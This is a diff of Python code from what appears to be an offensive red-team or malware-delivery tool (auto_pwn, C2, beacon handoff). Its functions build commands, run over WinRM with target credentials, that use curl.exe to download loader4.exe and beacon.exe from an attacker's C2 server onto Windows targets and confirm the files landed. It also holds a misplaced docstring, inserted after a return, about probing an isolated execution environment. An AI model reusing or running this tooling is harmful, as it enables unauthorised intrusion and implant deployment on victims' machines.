@@ -780,9 +780,7 @@ def _handoff_worker(
                             f"[handoff] shell spec {getattr(shell_spec, 'id', '?')} carries no windows "
                             "platform tag, but the target OS evidence says windows — Windows delivery path"
                         )
-                    client_id = _deliver_windows_beacon(
-                        payload, tlog, sessions_dir, target, wait_s
-                    )
+                    client_id = _deliver_windows_beacon(payload, tlog, sessions_dir, target, wait_s)
                     if client_id:
                         finish_beacon(client_id)
                     else:
@@ -1299,9 +1297,9 @@ def _deploy_windows_loader_winrm(
     # URL (403 on /s/loader4.exe)). A flat single fetch plus an explicit
     # size report decides the outcome; both C2 listeners serve /s/.
     fetch = (
-        "cmd /c curl.exe -s --max-time 20 -o \"%TEMP%\\loader4.exe\" "
+        'cmd /c curl.exe -s --max-time 20 -o "%TEMP%\\loader4.exe" '
         f"http://{lhost}:{http_port}/s/loader4.exe"
-        " & for %F in (\"%TEMP%\\loader4.exe\") do @echo LOADER:%~zF"
+        ' & for %F in ("%TEMP%\\loader4.exe") do @echo LOADER:%~zF'
     )
     # loader4 main() requires argc==4|5 with SEPARATE argv entries
     # (<Host> <Port> <Resource> [FluctuationMode]); a single comma string
@@ -1385,6 +1383,8 @@ def _deploy_windows_loader_winrm(
     else:
         tlog("[handoff] loader not visible yet — check-in may still land (stage wrap + fetch take a moment)")
     return True
+
+
 """Payload flag that probes the WHvP isolated execution environment after
 the Windows beacon deploys (auto_pwn -> HyperLoader integration)."""
 
@@ -1807,10 +1807,7 @@ def _deploy_windows_beacon_only(
     expected = beacon.stat().st_size
     url = f"https://{host}:{c2_port}/s/beacon.exe"
     remote = rf"%USERPROFILE%\Documents\{client_id}.exe"
-    fetch = (
-        f'cmd /c curl.exe -s -k --max-time 20 -o "{remote}" {url}'
-        f' & for %F in ("{remote}") do @echo BEACON:%~zF'
-    )
+    fetch = f'cmd /c curl.exe -s -k --max-time 20 -o "{remote}" {url} & for %F in ("{remote}") do @echo BEACON:%~zF'
     tlog(f"[handoff] beacon-only fallback: fetching {url} over WinRM")
     ok, output = _winrm_exec(target, user, password, fetch, _WINRM_EXEC_TIMEOUT_S)
     size = 0
